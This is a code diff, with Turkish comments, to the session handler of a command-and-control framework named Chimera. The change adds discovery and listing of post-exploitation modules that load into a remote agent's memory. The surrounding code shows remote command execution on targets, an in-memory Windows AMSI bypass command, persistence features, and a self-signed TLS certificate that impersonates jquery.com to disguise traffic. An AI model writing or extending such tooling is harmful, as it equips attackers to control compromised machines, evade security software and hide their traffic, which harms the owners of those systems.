@@ -4,6 +4,7 @@ Mevcut exploit/multi/handler mimarisine uygun özel handler sınıfı.
 Gelecekteki C2 (AES-256-GCM / ECDH) protokolüne hazırlık içerir.
 """
 
+import ast
 import base64
 import contextlib
 import os
@@ -15,6 +16,7 @@ import sys
 import threading
 import time
 from datetime import datetime
+from pathlib import Path
 from typing import Any
 
 from rich import print
@@ -29,6 +31,86 @@ KEY_FILE = os.path.join(CERTS_DIR, "server.key")
 
 # openssl subj değeri (kendi kendine imzalı sertifika)
 CERT_SUBJECT = "/C=US/ST=California/L=San Francisco/O=jQuery Inc/CN=jquery.com"
+
+
+def _project_root() -> Path:
+    """Handler dosyasından proje kök dizinini çözer."""
+    for parent in Path(__file__).resolve().parents:
+        if (parent / "core").is_dir() and (parent / "modules").is_dir():
+            return parent
+    return Path.cwd()
+
+
+def _default_module_dir() -> Path:
+    """Operatör tarafındaki standart Chimera modül dizini."""
+    return _project_root() / "modules" / "post" / "chimera"
+
+
+def _module_summary(source: str) -> str:
+    """Modül kaynağının ilk docstring satırını döndürür."""
+    try:
+        doc = ast.get_docstring(ast.parse(source)) or ""
+    except SyntaxError:
+        return ""
+    return doc.strip().splitlines()[0] if doc.strip() else ""
+
+
+def discover_local_modules(
+    base_dir: Path | str | None = None,
+) -> list[dict[str, str]]:
+    """
+    Yerel olarak yüklenebilecek Chimera modüllerini listeler.
+
+    Args:
+        base_dir (Path | str | None): Taranacak dizin. Verilmezse
+            `modules/post/chimera/` kullanılır.
+
+    Returns:
+        list[dict[str, str]]: `name`, `path`, `summary` alanlarını içeren kayıtlar.
+    """
+    base = Path(base_dir) if base_dir else _default_module_dir()
+    if not base.is_dir():
+        return []
+
+    modules: list[dict[str, str]] = []
+    for path in sorted(base.glob("*.py")):
+        if path.name.startswith("_"):
+            continue
+        try:
+            source = path.read_text(encoding="utf-8", errors="ignore")
+        except OSError:
+            continue
+        modules.append(
+            {
+                "name": path.stem,
+                "path": str(path),
+                "summary": _module_summary(source),
+            }
+        )
+    return modules
+
+
+def format_local_modules(
+    modules: list[dict[str, str]], base_dir: Path | str | None = None
+) -> str:
+    """Yüklenebilir modül listesini kullanıcıya gösterilecek metne çevirir."""
+    base = Path(base_dir) if base_dir else _default_module_dir()
+    if not modules:
+        return (
+            f"[!] Yüklenebilir modül bulunamadı: {base}\n"
+            "    loadmodule <dosya.py> ile istediğiniz yolu verebilirsiniz."
+        )
+
+    width = max(len(item["name"]) for item in modules)
+    lines = [f"[*] Yüklenebilir yerel modüller ({base}):"]
+    for item in modules:
+        summary = f" — {item['summary']}" if item["summary"] else ""
+        lines.append(f"  {item['name']:<{width}}  {item['path']}{summary}")
+    lines.append("")
+    lines.append("Yükle   : loadmodule <yol>")
+    lines.append("Çalıştır: runmodule <ad> [fonksiyon]")
+    lines.append("Yüklüleri gör: listmodules")
+    return "\n".join(lines)
 
 
 class Handler(BaseHandler):
@@ -445,6 +527,7 @@ class Handler(BaseHandler):
         print(
             f"[*] Chimera Session {self.session_id} aktif. Çıkmak için 'background' veya 'bg'."
         )
+        print("[*] Modül listesi: 'modules' | Tüm komutlar: 'help'")
         print("-" * 50)
 
         while True:
@@ -519,9 +602,10 @@ class Handler(BaseHandler):
   <komut>               - Sistem komutu çalıştır (örn: whoami, ipconfig)
 
 [Modül Yönetimi]
-  loadmodule <file>     - Python modülünü hafızaya yükle
-  runmodule <name> [func] - Yüklü modülü çalıştır
-  listmodules           - Yüklü modülleri listele
+  modules               - Yüklenebilir yerel modülleri listele
+  loadmodule <file>     - Python modülünü hafızaya yükle (boş bırakılırsa liste)
+  runmodule <name> [func] - Yüklü modülü çalıştır (func yoksa 'run')
+  listmodules           - Hedefte yüklü modülleri ve fonksiyonlarını listele
 
 [Evasion & Persistence]
   amsi_bypass           - Windows AMSI korumasını bellekte patchle (Bypass)
@@ -550,6 +634,11 @@ class Handler(BaseHandler):
                     print(help_text)
                     continue
 
+                # Yüklenebilir yerel modülleri listele
+                if cmd_lower in ("modules", "loadmodule", "loadmodule list"):
+                    print(format_local_modules(discover_local_modules()))
+                    continue
+
                 # Modül Yükleme: Yerel Python dosyasını uzak ajanın belleğine yükle
                 if cmd_lower.startswith("loadmodule "):
                     try:
@@ -559,6 +648,13 @@ class Handler(BaseHandler):
                             continue
 
                         file_path = parts[1].strip()
+                        if os.path.isdir(file_path):
+                            print(
+                                format_local_modules(
+                                    discover_local_modules(file_path), file_path
+                                )
+                            )
+                            continue
                         if not os.path.exists(file_path):
                             print(f"[!] Dosya bulunamadı: {file_path}")
                             continue
